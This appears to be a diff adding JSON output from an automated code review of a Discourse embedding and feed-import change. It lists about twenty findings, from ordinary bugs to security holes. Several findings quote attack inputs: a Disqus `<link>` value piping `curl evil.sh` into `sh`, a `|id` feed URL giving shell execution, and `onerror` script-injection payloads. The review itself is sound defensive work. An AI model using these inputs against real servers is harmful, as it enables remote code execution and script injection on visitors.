@@ -1,0 +1,146 @@
+{
+ "findings": [
+  {
+   "severity": "CONCERN",
+   "title": "Imported or embedded content can run script in visitors' browsers. `raw_html` posts skip PrettyText sanitizing, feed content is HTML-unescaped and stored as is, the URL is interpolated unescaped into the 'Imported from' link (topic_embed.rb:13), and both the forum and embed/best.html.erb render `cooked` raw.",
+   "description": "A feed item contains `<img src=x onerror=...>` or `<script>`, which is saved to `cooked` and executes for every reader. A raw_html post later edited by its author through the composer is also stored unsanitized.",
+   "category": null,
+   "location": "app/models/post.rb:133"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "A crafted URL can execute shell commands on the server, because `Kernel#open` with open-uri runs strings that start with `|`. `import_remote` is called by disqus.thor with the XML `<link>` before any URL check, and poll_feed.rb:29 passes the `feed_polling_url` setting to `open`. This file also never requires open-uri itself.",
+   "description": "A Disqus export containing `<link>|curl evil.sh|sh</link>` is imported and the command runs as the Discourse user. An admin setting feed_polling_url to `|id` gets code execution on the host.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:48"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Imported topic titles can carry raw HTML. `skip_validations: true` makes `save(validate: false)`, which also skips Topic's `before_validation` title sanitizing and cleaning, and `fancy_title` (SmartyPants) does not escape HTML.",
+   "description": "A feed item or remote page titled `<img src=x onerror=alert(1)>` is stored verbatim and can be rendered unescaped wherever fancy_title is used. A missing title is not rejected by validation.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:22"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "In production the embed page is unstyled and the embed script is not served. Neither `embed.css` nor `embed.js` is in `config.assets.precompile` (config/application.rb:61), and `config.assets.compile` is false.",
+   "description": "After `rake assets:precompile`, a blog that includes `<forum>/assets/embed.js` gets a 404 and no comments iframe appears. `stylesheet_link_tag 'embed'` also points to a missing file.",
+   "category": null,
+   "location": "app/views/layouts/embed.html.erb:4"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Feed polling crashes on common RSS feeds. `i.content` is nil when an item only has `<description>` or `<content:encoded>`, so `.scrub` raises NoMethodError.",
+   "description": "A standard RSS 2.0 feed with only `<description>` raises on the first item. Nothing is imported, and with `retry: false` this repeats every hour.",
+   "category": null,
+   "location": "app/jobs/scheduled/poll_feed.rb:35"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Feed import stops after a few topics when `embed_by_username` is an ordinary user. `skip_validations` bypasses neither the creation rate limiters nor `has_host_spam?`, and every imported post links to the same host.",
+   "description": "A non-staff user imports a 10-item feed: the second topic raises RateLimiter::LimitExceeded and aborts the loop. A low-trust user also gets posts rejected as host spam once the same host passes the threshold, and moderators are messaged.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:23"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Imported posts can miss post-processing, and failed creations are not handled cleanly. The outer `Topic.transaction` makes PostCreator enqueue jobs and publish before commit, and its inner `raise ActiveRecord::Rollback` is swallowed by the nested transaction. `post.present?` is then true for an unsaved post.",
+   "description": "Sidekiq runs `process_post` before commit, finds no post and returns. On a spam rollback the code reaches `TopicEmbed.create!(post_id: nil)`, which raises a DB not-null error instead of skipping the item.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:21"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Deleting an imported post or topic breaks polling and the embed. `embed.post` is nil for a trashed post, so `PostRevisor.new(nil).revise!` raises, and `topic_id_for_embed` still returns a deleted topic. poll_feed.rb also has no per-item error handling, so any bad item (such as a URL that `URI()` rejects) stops all later ones.",
+   "description": "A moderator deletes one imported post and its feed content later changes: every hourly poll dies with NoMethodError at that item. The blog's embed for a deleted topic shows an error to anonymous visitors.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:32"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Anonymous embed responses are cached by host and URI only, ignoring Referer. A cached page skips `ensure_embeddable` and carries the first visitor's referer in its postMessage script, and the 'loading' page is cached for 60s although it reloads after 30s.",
+   "description": "After one valid anonymous view, a request for the same URL with no or a foreign referer gets the cached page with `X-Frame-Options: ALLOWALL`. A visitor on the loading page reloads at 30s and gets the same stale spinner.",
+   "category": null,
+   "location": "app/controllers/embed_controller.rb:19"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Moving an imported first post to another topic turns it back into a markdown post. `PostMover#copy` calls PostCreator without the new `cook_method`, so the HTML is re-cooked and sanitized.",
+   "description": "A moderator splits a topic including post #1 of an imported article. The copy is rendered through the markdown pipeline, so formatting is lost or mangled, and the embed still points at the old topic.",
+   "category": null,
+   "location": "app/models/post_mover.rb:57"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Editing or replying on top of an imported post in the composer shows markdown literally. `cook_method` stays `raw_html` after a human edit, so the new raw text is stored as HTML without any rendering.",
+   "description": "A moderator edits an imported post and adds `**note**` on a new paragraph. The post shows literal asterisks and the line breaks collapse.",
+   "category": null,
+   "location": "app/models/post.rb:133"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "The same article can get several topics, because embed URLs are matched as exact strings with no normalizing. Query strings, fragments, trailing slashes and http/https all count as new pages, and the only gate is a spoofable Referer header.",
+   "description": "Visitors arriving with `?utm_source=x` create duplicate topics for one post. A script sending a forged Referer and `?n=1`, `?n=2` and so on creates unlimited topics.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:79"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Protocol-relative links and images are broken on import. `start_with?('/')` also matches `//cdn.example.com/a.png`, and stripping all leading slashes turns the CDN host into a path. Relative URLs without a leading slash are also left unresolved (same for `src` at line 70).",
+   "description": "`<img src='//cdn.example.com/a.png'>` from blog.com becomes `http://blog.com/cdn.example.com/a.png`, a 404. `images/a.png` resolves against the forum instead of the blog.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:64"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "The new gems were added only to Gemfile_rails4.lock. Gemfile.lock (the Rails 3 boot path) and Gemfile_rails_master.lock do not list `ruby-readability` or `simple-rss`.",
+   "description": "A `RAILS3=1 bundle install --deployment` fails because the Gemfile and Gemfile.lock disagree.",
+   "category": null,
+   "location": "Gemfile:210"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "The Disqus import lost behavior and became fragile. The `--category` option and the thread's original `created_at` are gone, and each thread now needs a live HTTP fetch with no error handling.",
+   "description": "One old thread URL returns 404, `open` raises OpenURI::HTTPError and the whole import aborts partway. Scripts that pass `-c` no longer categorize topics, and imported topics are dated today.",
+   "category": null,
+   "location": "lib/tasks/disqus.thor:148"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "With feed polling on, every unknown embed URL runs a full feed poll inside the retrieval, and any feed error prevents the HTTP fallback. These polls can also run concurrently with each other and the hourly job, racing on the unique `embed_url` index.",
+   "description": "The feed contains one item with nil content: `PollFeed#execute` raises and the requested article is never fetched, so the iframe stays on 'Loading Discussion...'.",
+   "category": null,
+   "location": "lib/topic_retriever.rb:41"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "`force: true` was added to an existing migration (and is used in 20131217174004_create_topic_embeds.rb). It silently drops an existing table and its data instead of failing.",
+   "description": "On a database that already has `top_topics` but lacks this schema_migrations entry, migrating drops the table's contents.",
+   "category": null,
+   "location": "db/migrate/20131223171005_create_top_topics.rb:3"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "`<%- end if %>` leaves a dangling `if` modifier that takes the next template statement as its condition. The page renders only because that output append is truthy.",
+   "description": "The whole if/else header block is conditional on the following buffer append, so a later template edit can silently hide the button or cause a syntax error.",
+   "category": null,
+   "location": "app/views/embed/best.html.erb:6"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "The referer is placed in a JavaScript string with HTML escaping instead of JavaScript escaping. Backslashes pass through and `&` becomes `&amp;`.",
+   "description": "A referer ending in a backslash escapes the closing quote, causing a syntax error so the iframe is never resized.",
+   "category": null,
+   "location": "app/views/layouts/embed.html.erb:11"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "The message origin check is a substring match, so look-alike origins pass.",
+   "description": "With `discourseUrl = 'https://forum.example.com/'`, a message from `https://forum.example.co` is accepted and can set the iframe height.",
+   "category": null,
+   "location": "app/assets/javascripts/embed.js:17"
+  }
+ ],
+ "cost_usd": 0.5290980000000001,
+ "duration_seconds": 139.1770739555359
+}
